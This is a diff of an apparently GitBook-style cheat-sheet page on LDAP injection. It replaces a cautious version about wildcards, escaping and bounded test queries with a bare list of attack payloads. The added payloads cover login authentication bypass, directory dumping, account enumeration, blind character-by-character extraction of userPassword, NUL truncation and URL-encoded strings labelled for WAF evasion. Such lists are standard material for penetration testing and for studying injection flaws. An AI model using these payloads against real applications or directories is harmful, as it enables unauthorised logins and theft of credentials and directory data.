@@ -37,45 +37,83 @@ LDAP injection occurs when input changes an LDAP search filter's syntax. A filte
 
 <details open>
 
-<summary>Value-Level Wildcards</summary>
+<summary>Authentication Bypass Filters</summary>
 
-These inputs assume a search shaped as (uid=INPUT). A wildcard is an LDAP substring or presence operator, not a SQL wildcard.
-
-{% code title="Exact account-name control" overflow="wrap" %}
+{% code title="Login forms where input is concatenated into a search filter like (uid=$user)" overflow="wrap" %}
 ```text
-demo
+*)(uid=*))(|(uid=*
 ```
 {% endcode %}
 
-{% code title="Presence wildcard" overflow="wrap" %}
+{% code title="Filters of form (&amp;(uid=$user)(userPassword=$pass))" overflow="wrap" %}
+```text
+*)(|(uid=*))
+```
+{% endcode %}
+
+{% code title="OpenLDAP / RFC 4526-compliant servers; target a valid account such as admin" overflow="wrap" %}
+```text
+admin)(&)
+```
+{% endcode %}
+
+{% code title="AND-joined filters where you know a valid username" overflow="wrap" %}
+```text
+admin)(!(&(1=0)
+```
+{% endcode %}
+
+{% code title="Filters that test (userPassword=$pass) directly" overflow="wrap" %}
+```text
+*)(userPassword=*)
+```
+{% endcode %}
+
+{% code title="Minimal/naive filters; quick first test for injectability" overflow="wrap" %}
 ```text
 *
 ```
 {% endcode %}
 
-In (uid=*), this matches entries with a uid attribute.
+</details>
 
-{% code title="Prefix matching" overflow="wrap" %}
+<details open>
+
+<summary>AND / OR Filter Manipulation</summary>
+
+{% code title="Search filter (&amp;(attr=$input)) — closing paren restores valid syntax" overflow="wrap" %}
 ```text
-demo*
+*)(|(objectClass=*
 ```
 {% endcode %}
 
-{% code title="Suffix matching" overflow="wrap" %}
+{% code title="AND-based filters; useful for dumping the directory" overflow="wrap" %}
 ```text
-*demo
+x)(&(objectClass=*)(objectClass=*
 ```
 {% endcode %}
 
-{% code title="Contains matching" overflow="wrap" %}
+{% code title="Servers honoring RFC 4526 extensible match true/false filters" overflow="wrap" %}
 ```text
-*demo*
+(&)
 ```
 {% endcode %}
 
-{% code title="Known non-matching control" overflow="wrap" %}
+{% code title="OR-joined search filters where balanced parentheses are required" overflow="wrap" %}
 ```text
-NO_SUCH_UID_MARKER_01
+)(cn=*))(|(cn=*
+```
+{% endcode %}
+
+{% code title="Backends in C/older libraries where %00 terminates the string" overflow="wrap" %}
+```text
+*))%00
+```
+{% endcode %}
+
+{% code title="Initial detection of LDAP injection points" overflow="wrap" %}
+```text
+*()|%26'
 ```
 {% endcode %}
 
@@ -83,100 +121,126 @@ NO_SUCH_UID_MARKER_01
 
 <details open>
 
-<summary>Full Boolean Filters</summary>
+<summary>Wildcard &amp; Attribute Enumeration</summary>
 
-These are complete filters for a filter-accepting endpoint or an LDAP client. They are not values to paste blindly into a single attribute equality.
-
-{% code title="Intersect two conditions" overflow="wrap" %}
-```ldap
-(&(objectClass=person)(uid=demo))
+{% code title="Any LDAP filter value; the core LDAP wildcard" overflow="wrap" %}
+```text
+*
 ```
 {% endcode %}
 
-{% code title="Select either of two accounts" overflow="wrap" %}
-```ldap
-(|(uid=demo)(uid=second-demo))
+{% code title="User/attribute discovery via response-count differences" overflow="wrap" %}
+```text
+a*
 ```
 {% endcode %}
 
-{% code title="Exclude one account from a class" overflow="wrap" %}
-```ldap
-(&(objectClass=person)(!(uid=demo)))
+{% code title="Targeted enumeration of accounts or groups" overflow="wrap" %}
+```text
+*admin*
 ```
 {% endcode %}
 
-{% code title="Compare present and absent attributes" overflow="wrap" %}
-```ldap
-(mail=*)
-(!(mail=*))
+{% code title="Attribute-presence enumeration; swap mail for any attribute name" overflow="wrap" %}
+```text
+*)(mail=*)
 ```
 {% endcode %}
 
-Submit as separate filters; results depend on directory schema and visibility.
-
-{% code title="Illustrate a widened authentication filter" overflow="wrap" %}
-```ldap
-(&(uid=*)(userPassword=*))
+{% code title="Misconfigured directories granting userPassword read access" overflow="wrap" %}
+```text
+*)(userPassword=*)
 ```
 {% endcode %}
 
-Only relevant if the application uses direct password equality in LDAP filters. LDAP bind authentication is a different mechanism and is not bypassed by this filter.
+{% code title="Active Directory and standard inetOrgPerson schemas" overflow="wrap" %}
+```text
+*)(|(objectClass=user)(objectClass=person))
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Syntax Errors & Escaping</summary>
+<summary>Blind Boolean Extraction</summary>
 
-[RFC 4515](https://datatracker.ietf.org/doc/html/rfc4515) uses hexadecimal backslash escapes for special filter-value bytes. This escaping does not substitute for DN escaping.
-
-{% code title="Literal asterisk rather than wildcard" overflow="wrap" %}
-```ldap
-(uid=demo\2a)
+{% code title="Blind LDAPi where only success/failure is observable; iterate per char" overflow="wrap" %}
+```text
+*)(uid=admin)(userPassword=a*
 ```
 {% endcode %}
 
-{% code title="Literal parentheses in a value" overflow="wrap" %}
-```ldap
-(cn=demo\28test\29)
+{% code title="Sequential brute-force of an attribute value via wildcard prefix" overflow="wrap" %}
+```text
+*)(uid=admin)(userPassword=ab*
 ```
 {% endcode %}
 
-{% code title="Literal backslash in a value" overflow="wrap" %}
-```ldap
-(cn=demo\5ctest)
+{% code title="Exfiltrating arbitrary readable attributes blindly" overflow="wrap" %}
+```text
+admin)(description=S*)
 ```
 {% endcode %}
 
-{% code title="NUL byte representation" overflow="wrap" %}
-```ldap
-(description=probe\00marker)
+{% code title="Faster blind extraction where ordering matching rules are supported" overflow="wrap" %}
+```text
+admin)(cn>=m)
 ```
 {% endcode %}
 
-NUL handling and matching depend on the attribute syntax.
-
-{% code title="Unbalanced filter control" overflow="wrap" %}
-```ldap
-(uid=demo
+{% code title="Servers supporting &lt;= ordering matches; speeds up blind dumps" overflow="wrap" %}
+```text
+admin)(cn<=m)
 ```
 {% endcode %}
 
-A parser error suggests filter parsing but does not prove input can alter the query.
+{% code title="Active Directory; verify attribute states without reading them directly" overflow="wrap" %}
+```text
+admin)(badPwdCount=0)
+```
+{% endcode %}
 
 </details>
 
 <details open>
 
-<summary>Client-Side Verification</summary>
+<summary>Special Characters &amp; Encoding Notes</summary>
 
-Run queries against the intended directory with its actual base DN and bind requirements. This example prompts for the password instead of storing it in shell history.
+{% code title="Reference set of LDAP search-filter special characters" overflow="wrap" %}
+```text
+\28 \29 \2a \5c \00
+```
+{% endcode %}
 
-{% code title="Execute a bounded directory search" overflow="wrap" %}
-```bash
-ldapsearch -x -H 'ldaps://directory.example' -D 'cn=reader,dc=example,dc=com' -W -b 'dc=example,dc=com' -s sub -z 10 '(uid=demo)' uid cn
+{% code title="Web apps that URL-decode input prior to building the filter" overflow="wrap" %}
+```text
+%2a
+```
+{% endcode %}
+
+{% code title="WAF/input-filter evasion on HTTP-fronted LDAP queries" overflow="wrap" %}
+```text
+%28%7c%28uid%3d%2a%29%29
+```
+{% endcode %}
+
+{% code title="Probing escaping logic; \7c is the pipe character" overflow="wrap" %}
+```text
+\2a)(uid=\2a))(\7c(uid=\2a
+```
+{% endcode %}
+
+{% code title="Inputs concatenated into a DN rather than a search filter" overflow="wrap" %}
+```text
+#dn
+```
+{% endcode %}
+
+{% code title="When the application suffixes extra filter terms after user input" overflow="wrap" %}
+```text
+*)(objectClass=*))(&(objectClass=void
 ```
 {% endcode %}
 
 </details>
-
